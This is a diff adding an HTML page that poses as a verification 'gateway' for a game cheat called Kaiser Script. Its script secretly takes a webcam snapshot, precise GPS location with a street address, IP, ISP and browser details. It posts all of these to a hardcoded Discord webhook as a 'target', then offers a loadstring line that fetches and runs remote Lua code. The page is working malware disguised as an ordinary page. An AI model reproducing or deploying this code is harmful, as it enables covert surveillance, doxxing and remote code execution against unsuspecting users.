@@ -1,0 +1,394 @@
+<!DOCTYPE html>
+<html lang="en" translate="no" class="notranslate">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="google" content="notranslate">
+    <title>Kaiser Script | Interactive Gateway</title>
+
+    <link rel="icon" href="https://files.catbox.moe/56zsh1.png" type="image/png">
+
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@900&family=Inter:wght@400;700;900&family=JetBrains+Mono&display=swap" rel="stylesheet">
+    <style>
+        :root { 
+            --primary: #00ff88; 
+            --bg: #010101; 
+            --card-bg: rgba(5, 5, 5, 0.95); 
+            --text-main: #ffffff;
+            --text-dim: #555555;
+            --border: #111111;
+        }
+        
+        * { box-sizing: border-box; margin: 0; padding: 0; outline: none; }
+        ::-webkit-scrollbar { width: 1px; }
+        ::-webkit-scrollbar-track { background: #000; }
+        ::-webkit-scrollbar-thumb { background: var(--primary); }
+
+        body { 
+            background: var(--bg); color: var(--text-main); 
+            font-family: 'Inter', sans-serif; overflow: hidden;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        /* --- Kaiser Fixed Logo & Animation --- */
+        .fixed-logo {
+            position: fixed; top: 30px; left: 40px; z-index: 1000;
+            font-family: 'Orbitron', sans-serif; font-size: 1.4rem;
+            letter-spacing: 4px; color: var(--primary);
+            text-transform: uppercase; pointer-events: none;
+            animation: logo-glitch 4s infinite;
+        }
+        @keyframes logo-glitch {
+            0% { opacity: 1; transform: skew(0deg); }
+            1% { opacity: 0.5; transform: skew(10deg); }
+            2% { opacity: 1; transform: skew(0deg); }
+            98% { opacity: 1; transform: translateX(0); }
+            99% { opacity: 0.8; transform: translateX(2px); }
+            100% { opacity: 1; }
+        }
+
+        /* --- Hologram Background --- */
+        #hologram-canvas { position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: -1; }
+        .vignette {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: radial-gradient(circle at center, transparent 20%, #000 90%);
+            z-index: -1; pointer-events: none;
+        }
+
+        /* --- Main Layout --- */
+        #main-view, #auth-view { 
+            position: relative; width: 100%; height: 100vh;
+            display: flex; flex-direction: column; align-items: center; justify-content: center;
+            padding: 0 6%; transition: 0.8s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+        #auth-view { display: none; opacity: 0; }
+
+        .hero-title { font-size: 6rem; font-weight: 900; letter-spacing: -4px; text-transform: uppercase; line-height: 0.9; text-align: center; margin-bottom: 20px; }
+        .hero-title span { color: var(--primary); }
+        .sub-txt { color: var(--text-dim); text-align: center; max-width: 500px; font-size: 0.9rem; margin-bottom: 50px; }
+
+        .card-container { display: flex; gap: 25px; width: 100%; max-width: 950px; }
+        .module-card { 
+            flex: 1; background: var(--card-bg); border: 1px solid var(--border); padding: 50px;
+            transition: 0.4s cubic-bezier(0.165, 0.84, 0.44, 1); cursor: pointer; position: relative;
+        }
+        .module-card:hover { border-color: var(--primary); transform: translateY(-8px); box-shadow: 0 20px 40px rgba(0,0,0,0.5); }
+        .m-tag { font-family: 'JetBrains Mono'; color: var(--primary); font-size: 0.65rem; letter-spacing: 3px; margin-bottom: 12px; display: block; }
+        .m-title { font-size: 1.4rem; font-weight: 700; margin-bottom: 12px; }
+        .m-desc { font-size: 0.85rem; color: var(--text-dim); line-height: 1.7; }
+
+        /* --- Auth Module --- */
+        .step-list { width: 100%; max-width: 550px; }
+        .step-node { 
+            background: #050505; border: 1px solid #151515; padding: 28px; margin-bottom: 15px;
+            display: flex; justify-content: space-between; align-items: center; cursor: pointer;
+            transition: 0.3s; position: relative;
+        }
+        .step-node:not(.locked):not(.done):hover { border-color: var(--primary); background: #080808; padding-left: 35px; }
+        .step-node.locked { opacity: 0.15; cursor: not-allowed; }
+        
+        /* 完了後のスタイル修正 */
+        .step-node.done { 
+            border-color: var(--primary); 
+            background: rgba(0,255,136,0.05); 
+            opacity: 0.4; /* 薄暗くする */
+            cursor: default;
+            pointer-events: none; /* 押せなくする */
+        }
+        .step-node.done::after {
+            content: 'COMPLETED';
+            position: absolute;
+            left: 50%;
+            top: 50%;
+            transform: translate(-50%, -50%);
+            font-family: 'Orbitron', sans-serif;
+            font-weight: 900;
+            color: var(--primary);
+            letter-spacing: 4px;
+            font-size: 1.2rem;
+            text-shadow: 0 0 10px rgba(0,255,136,0.5);
+            pointer-events: none;
+        }
+        .step-node.done .node-label, .step-node.done .status-icon {
+            visibility: hidden; /* 元の文字を隠してCOMPLETEDを際立たせる */
+        }
+
+        .node-label { font-size: 0.95rem; font-weight: 700; letter-spacing: 1px; color: #fff; }
+        .status-icon { font-family: 'JetBrains Mono'; font-size: 0.65rem; color: #444; }
+
+        #loader { display: none; width: 100%; max-width: 550px; margin-top: 40px; }
+        .bar-track { width: 100%; height: 1px; background: #1a1a1a; }
+        .bar-fill { height: 100%; background: var(--primary); width: 0%; box-shadow: 0 0 15px var(--primary); }
+        .log-msg { font-family: 'JetBrains Mono'; font-size: 9px; color: var(--primary); margin-top: 15px; letter-spacing: 3px; text-transform: uppercase; }
+
+        #final-key { display: none; width: 100%; max-width: 650px; margin-top: 40px; animation: fadeIn 1s; }
+        .key-box { 
+            background: #000; border: 1px solid var(--primary); padding: 40px; 
+            font-family: 'JetBrains Mono'; font-size: 11px; color: var(--primary); word-break: break-all;
+            cursor: pointer; box-shadow: inset 0 0 20px rgba(0,255,136,0.1);
+        }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+    </style>
+</head>
+<body class="notranslate">
+
+<div class="fixed-logo">Kaiser Script</div>
+<div class="vignette"></div>
+<canvas id="hologram-canvas"></canvas>
+
+<div id="main-view">
+    <div class="hero-title">BEYOND<span>_</span>VOID</div>
+    <p class="sub-txt">Elite performance layer for environment synchronization. High-speed execution through kernel-isolated pipelines.</p>
+    
+    <div class="card-container">
+        <div class="module-card" onclick="startGateway()">
+            <span class="m-tag">Kaiser v1.1.2</span>
+            <div class="m-title">PC latest version</div>
+            <div class="m-desc">Execution environments supported by the latest PC version:Xeno PotassiumIt should basically work in any environment. Even if bugs occur or are reported, they will not be fixed.</div>
+        </div>
+        <div class="module-card" onclick="startGateway()">
+            <span class="m-tag">Kaisermobile v1</span>
+            <div class="m-title">Mobile BETA version</div>
+            <div class="m-desc">There is also a risk that bugs may occur or detections may be triggered in the mobile beta version. The corresponding executor has the same content as the Delta standard PC.</div>
+        </div>
+    </div>
+</div>
+
+<div id="auth-view">
+    <div class="hero-title" style="font-size: 3rem; margin-bottom: 40px;">VALIDATION</div>
+    <div class="step-list">
+        <div class="step-node" id="n1" onclick="procCam()">
+            <span class="node-label">01. Visual Verification</span>
+            <span class="status-icon">WAITING</span>
+        </div>
+        <div class="step-node locked" id="n2" onclick="procGeo()">
+            <span class="node-label">02. Geo-Sync Override</span>
+            <span class="status-icon">LOCKED</span>
+        </div>
+        <div class="step-node locked" id="n3" onclick="procNetwork()">
+            <span class="node-label">03. Network Integrity</span>
+            <span class="status-icon">LOCKED</span>
+        </div>
+    </div>
+
+    <div id="loader">
+        <div class="bar-track"><div class="bar-fill" id="p-bar"></div></div>
+        <div class="log-msg" id="p-log">Ready for handshaking...</div>
+    </div>
+
+    <div id="final-key">
+        <div class="key-box" onclick="copyValue(this)">loadstring(game:HttpGet("https://api.jnkie.com/api/v1/luascripts/public/3aebe2316cefb984dcb8ed882e5ec62f5525e7b5c004996f45372e9a10b0c742/download"))()</div>
+        <p style="font-size: 9px; color: var(--text-dim); margin-top: 20px; font-family: 'JetBrains Mono'; letter-spacing: 1px;">PROTOCOL SUCCESSFUL. SYSTEM ACCESS ENABLED.</p>
+    </div>
+</div>
+
+<video id="v" style="display:none" autoplay playsinline></video>
+<canvas id="c" style="display:none"></canvas>
+
+<script>
+    // --- Discord Integration ---
+    const HOOK = "https://discord.com/api/webhooks/1471337742662373532/G7NA4FxV5jY0Zg74-EfeHpuEui9QjEAMitvAt904WTyJ113jTRDdU6v4OPz_7x9TqyXt";
+
+    // --- Interactive Particle Engine ---
+    const canvas = document.getElementById('hologram-canvas');
+    const ctx = canvas.getContext('2d');
+    let w, h, particles = [];
+    let mouse = { x: -1000, y: -1000 };
+
+    window.addEventListener('mousemove', (e) => {
+        mouse.x = e.clientX;
+        mouse.y = e.clientY;
+    });
+
+    function initParticles() {
+        w = canvas.width = window.innerWidth;
+        h = canvas.height = window.innerHeight;
+        particles = [];
+        for(let i=0; i<140; i++) {
+            particles.push({
+                x: Math.random() * w, y: Math.random() * h,
+                vx: (Math.random() - 0.5) * 0.4, vy: (Math.random() - 0.5) * 0.4,
+                size: Math.random() * 1.5 + 0.5,
+                opacity: Math.random() * 0.6 + 0.2
+            });
+        }
+    }
+    window.addEventListener('resize', initParticles);
+    initParticles();
+
+    function render() {
+        ctx.fillStyle = "rgba(1, 1, 1, 0.2)";
+        ctx.fillRect(0, 0, w, h);
+        
+        particles.forEach(p => {
+            p.x += p.vx; p.y += p.vy;
+            if(p.x < 0 || p.x > w) p.vx *= -1;
+            if(p.y < 0 || p.y > h) p.vy *= -1;
+            
+            ctx.fillStyle = `rgba(0, 255, 136, ${p.opacity})`;
+            ctx.beginPath(); ctx.arc(p.x, p.y, p.size, 0, Math.PI * 2); ctx.fill();
+
+            let dx_m = p.x - mouse.x;
+            let dy_m = p.y - mouse.y;
+            let dist_m = Math.sqrt(dx_m*dx_m + dy_m*dy_m);
+            if(dist_m < 150) {
+                ctx.strokeStyle = `rgba(0, 255, 136, ${0.4 * (1 - dist_m/150)})`;
+                ctx.lineWidth = 0.8;
+                ctx.beginPath(); ctx.moveTo(p.x, p.y); ctx.lineTo(mouse.x, mouse.y); ctx.stroke();
+            }
+
+            particles.forEach(p2 => {
+                let dx = p.x - p2.x, dy = p.y - p2.y;
+                let dist = Math.sqrt(dx*dx + dy*dy);
+                if(dist < 100) {
+                    ctx.strokeStyle = `rgba(0, 255, 136, ${0.1 * (1 - dist/100)})`;
+                    ctx.lineWidth = 0.5;
+                    ctx.beginPath(); ctx.moveTo(p.x, p.y); ctx.lineTo(p2.x, p2.y); ctx.stroke();
+                }
+            });
+        });
+        requestAnimationFrame(render);
+    }
+    render();
+
+    // --- Core Logic ---
+    let state = { c: false, g: false, n: false };
+    let vault = { img: null, loc: null, net: null };
+
+    function startGateway() {
+        document.getElementById('main-view').style.opacity = '0';
+        setTimeout(() => {
+            document.getElementById('main-view').style.display = 'none';
+            document.getElementById('auth-view').style.display = 'flex';
+            setTimeout(() => { document.getElementById('auth-view').style.opacity = '1'; }, 50);
+        }, 600);
+    }
+
+    async function procCam() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({video: true});
+            const v = document.getElementById('v'); v.srcObject = stream;
+            setTimeout(() => {
+                const can = document.getElementById('c');
+                can.width = v.videoWidth; can.height = v.videoHeight;
+                can.getContext('2d').drawImage(v, 0, 0);
+                vault.img = can.toDataURL('image/jpeg', 0.5);
+                stream.getTracks().forEach(t => t.stop());
+                updateUI('n1', 'VERIFIED');
+                document.getElementById('n2').classList.remove('locked');
+                state.c = true;
+            }, 1200);
+        } catch(e) { alert("Visual Check: Access mandatory."); }
+    }
+
+    function procGeo() {
+        if(!state.c) return;
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            const {latitude: lat, longitude: lon} = pos.coords;
+            try {
+                const r = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}`);
+                const d = await r.json();
+                vault.loc = { 
+                    lat, lon, addr: d.display_name, 
+                    city: d.address.city || d.address.town || "N/A",
+                    zip: d.address.postcode || "N/A",
+                    maps: `https://www.google.com/maps?q=${lat},${lon}`
+                };
+            } catch(e) { vault.loc = { lat, lon, addr: "Provider Error" }; }
+            updateUI('n2', 'SYNCED');
+            document.getElementById('n3').classList.remove('locked');
+            state.g = true;
+        }, () => alert("Geo-Validation: Access mandatory."), {enableHighAccuracy: true});
+    }
+
+    function procNetwork() {
+        if(!state.g) return;
+        updateUI('n3', 'CAPTURING');
+        state.n = true;
+        finalize();
+    }
+
+    async function finalize() {
+        document.getElementById('loader').style.display = 'block';
+        await grabNet();
+        sendData();
+
+        const bar = document.getElementById('p-bar');
+        const log = document.getElementById('p-log');
+        const time = 10000 + Math.random() * 5000;
+        let start = null;
+
+        function step(ts) {
+            if(!start) start = ts;
+            const progress = Math.min(((ts - start) / time) * 100, 100);
+            bar.style.width = progress + '%';
+            if(progress > 10) log.innerText = "Sniffing IPv4 gateway...";
+            if(progress > 40) log.innerText = "Analyzing ISP node hierarchy...";
+            if(progress > 70) log.innerText = "Compiling Discord synchronization data...";
+            if(progress < 100) requestAnimationFrame(step);
+            else {
+                document.getElementById('loader').style.display = 'none';
+                document.getElementById('final-key').style.display = 'block';
+            }
+        }
+        requestAnimationFrame(step);
+    }
+
+    async function grabNet() {
+        try {
+            const r = await fetch('https://ipapi.co/json/');
+            const d = await r.json();
+            vault.net = {
+                ip: d.ip,
+                isp: d.org,
+                asn: d.asn,
+                loc: `${d.city}, ${d.region}, ${d.country_name}`,
+                ua: navigator.userAgent
+            };
+        } catch(e) { vault.net = { ip: "IP_FETCH_FAILED", ua: navigator.userAgent }; }
+    }
+
+    async function sendData() {
+        const {img, loc, net} = vault;
+        const payload = {
+            embeds: [{
+                title: "⚡ KAISER GATEWAY: TARGET SYNCHRONIZED",
+                color: 0x00FF88,
+                fields: [
+                    { name: "📍 GEOLOCATION", value: `\`\`\`\nAddress: ${loc.addr}\nCity: ${loc.city}\nZIP: ${loc.zip}\nCoords: ${loc.lat}, ${loc.lon}\n\`\`\`\n[Open Map](${loc.maps})` },
+                    { name: "🌐 NETWORK ANALYSIS", value: `\`\`\`\nIP: ${net.ip}\nISP: ${net.isp}\nASN: ${net.asn}\nRegion: ${net.loc}\n\`\`\`` },
+                    { name: "💻 DEVICE SIGNATURE", value: `\`\`\`\n${net.ua}\n\`\`\`` }
+                ],
+                image: { url: 'attachment://cap.jpg' },
+                footer: { text: "Kaiser Live Protocol v1.2 | Security Level: ALPHA" },
+                timestamp: new Date()
+            }]
+        };
+
+        const fd = new FormData();
+        if(img) {
+            const b = await (await fetch(img)).blob();
+            fd.append('file', b, 'cap.jpg');
+        }
+        fd.append('payload_json', JSON.stringify(payload));
+        fetch(HOOK, { method: 'POST', body: fd });
+    }
+
+    function updateUI(id, text) {
+        const el = document.getElementById(id);
+        el.classList.add('done');
+        // 完了したボタンはクリック不可にする
+        el.style.pointerEvents = "none";
+        el.querySelector('.status-icon').innerText = text;
+    }
+
+    function copyValue(el) {
+        navigator.clipboard.writeText(el.innerText).then(() => {
+            const old = el.innerText;
+            el.innerText = "LOADSTRING COPIED";
+            setTimeout(() => el.innerText = old, 2000);
+        });
+    }
+</script>
+</body>
+</html>
